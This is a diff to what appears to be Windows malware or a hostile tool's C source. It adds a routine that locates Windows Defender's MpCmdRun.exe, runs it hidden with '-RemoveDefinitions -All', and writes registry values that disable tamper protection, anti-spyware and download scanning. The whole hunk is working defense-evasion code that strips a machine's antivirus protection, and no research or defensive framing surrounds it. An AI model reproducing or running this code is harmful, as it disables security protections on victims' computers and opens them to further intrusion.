@@ -122,16 +122,42 @@ static void _reg_dword(HKEY root, const WCHAR* path, const WCHAR* name, DWORD v)
     pRegCloseKey(k);
 }
 
+static BOOL _mp_path(WCHAR* out) {
+    WCHAR best[MAX_PATH] = {0};
+    WIN32_FIND_DATAW fd;
+    HANDLE h = FindFirstFileW(L"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\*", &fd);
+    if (h != INVALID_HANDLE_VALUE) {
+        do {
+            if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
+            if (!lstrcmpW(fd.cFileName, L".") || !lstrcmpW(fd.cFileName, L"..")) continue;
+            WCHAR f[MAX_PATH];
+            lstrcpyW(f, L"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\");
+            lstrcatW(f, fd.cFileName); lstrcatW(f, L"\\MpCmdRun.exe");
+            if (GetFileAttributesW(f) == INVALID_FILE_ATTRIBUTES) continue;
+            if (!best[0] || lstrcmpiW(f, best) > 0) lstrcpyW(best, f);
+        } while (FindNextFileW(h, &fd));
+        FindClose(h);
+    }
+    if (best[0]) { lstrcpyW(out, best); return TRUE; }
+    WCHAR s[MAX_PATH];
+    GetSystemDirectoryW(s, MAX_PATH); lstrcatW(s, L"\\MpCmdRun.exe");
+    if (GetFileAttributesW(s) != INVALID_FILE_ATTRIBUTES) { lstrcpyW(out, s); return TRUE; }
+    lstrcpyW(s, L"C:\\Program Files\\Windows Defender\\MpCmdRun.exe");
+    if (GetFileAttributesW(s) != INVALID_FILE_ATTRIBUTES) { lstrcpyW(out, s); return TRUE; }
+    return FALSE;
+}
 static void _defender_off() {
     _trace("DEF-OFF");
-    WCHAR p[MAX_PATH]; GetSystemDirectoryW(p, MAX_PATH); lstrcatW(p, L"\\MpCmdRun.exe");
+    WCHAR p[MAX_PATH];
+    if (!_mp_path(p)) { _trace("DEF-NOMP"); _trace("DEF-END"); return; }
+    _tracew(p);
     WCHAR c[MAX_PATH + 64];
     lstrcpyW(c, L"\""); lstrcatW(c, p); lstrcatW(c, L"\" -RemoveDefinitions -All");
     STARTUPINFOW si; PROCESS_INFORMATION pi;
     ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
     BOOL r = CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi);
     _trace(r ? "DEF-MP-OK" : "DEF-MP-FAIL");
-    if (r) { DWORD ec = 0; WaitForSingleObject(pi.hProcess, 60000); GetExitCodeProcess(pi.hProcess, &ec); _trace(ec == 0 ? "DEF-MP-DONE" : "DEF-MP-EXIT"); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
+    if (r) { DWORD ec = 0; WaitForSingleObject(pi.hProcess, 90000); GetExitCodeProcess(pi.hProcess, &ec); _trace(ec == 0 ? "DEF-MP-DONE" : "DEF-MP-EXIT"); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
     _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows Defender\\Features", L"TamperProtection", 4);
     _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender", L"DisableAntiSpyware", 1);
     _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender", L"DisableIOAVProtection", 1);
